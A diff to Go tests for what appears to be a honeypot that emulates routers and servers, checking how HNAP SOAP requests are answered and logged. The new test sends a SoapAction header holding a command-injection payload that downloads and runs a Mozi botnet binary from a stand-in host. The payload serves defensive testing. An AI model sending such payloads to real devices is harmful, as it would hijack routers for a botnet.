@@ -33,7 +33,7 @@ func TestHNAPShortBodyReplay(t *testing.T) {
 		t.Fatal(err)
 	}
 	t.Cleanup(func() { _ = st.Close() })
-	srv := &Server{Runner: holodeck.New(holodeck.Config{Env: persona, Store: st}), Port: 80}
+	srv := &Server{Runner: holodeck.New(holodeck.Config{Env: persona, Store: st}), Port: 80, DeviceFixtures: true}
 	const envelope = `<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><AddPortMapping xmlns="http://purenetworks.com/HNAP1/"/></soap:Body></soap:Envelope>`
 	send := func(body string, short bool) *httptest.ResponseRecorder {
 		req := httptest.NewRequest(http.MethodPost, "/HNAP1/", strings.NewReader(body))
@@ -89,5 +89,43 @@ func TestHNAPShortBodyReplay(t *testing.T) {
 	}
 	if !incomplete {
 		t.Fatal("successful short body was not audited as incomplete")
+	}
+}
+
+// TestHNAPOnlyOnDevices checks that a persona without device fixtures answers
+// HNAP as its own application would, recording the command unrouted.
+func TestHNAPOnlyOnDevices(t *testing.T) {
+	persona, err := debianriscv.New(nil, debianriscv.Config{Hostname: "hnap-test"})
+	if err != nil {
+		t.Fatal(err)
+	}
+	st, err := store.Open(t.Context(), "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { st.Close() }) //nolint:errcheck // in-memory store
+	srv := &Server{Runner: holodeck.New(holodeck.Config{Env: persona, Store: st}), Port: 80}
+	const envelope = `<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"><soap:Body><AddPortMapping xmlns="http://purenetworks.com/HNAP1/"/></soap:Body></soap:Envelope>`
+	req := httptest.NewRequest(http.MethodPost, "/HNAP1/", strings.NewReader(envelope))
+	req.RemoteAddr = "192.0.2.1:1234"
+	req.Header.Set("SoapAction", "http://purenetworks.com/HNAP1/`cd /tmp && wget http://192.0.2.9/Mozi.m && chmod 777 Mozi.m && ./Mozi.m`")
+	rec := httptest.NewRecorder()
+	srv.ServeHTTP(rec, req)
+	if strings.Contains(rec.Body.String(), "AddPortMapping") {
+		t.Fatalf("non-device persona answered HNAP: %d %q", rec.Code, rec.Body.String())
+	}
+	sessions, err := st.ListSessions(t.Context(), 10)
+	if err != nil {
+		t.Fatal(err)
+	}
+	var unrouted bool
+	for _, session := range sessions {
+		if session.AuthMethod == "http/hnap-soapaction" {
+			t.Fatalf("non-device persona ran the HNAP command as a router: %+v", session)
+		}
+		unrouted = unrouted || session.AuthMethod == "http/unrouted-injection"
+	}
+	if !unrouted {
+		t.Fatal("HNAP command was not recorded as an unrouted injection")
 	}
 }
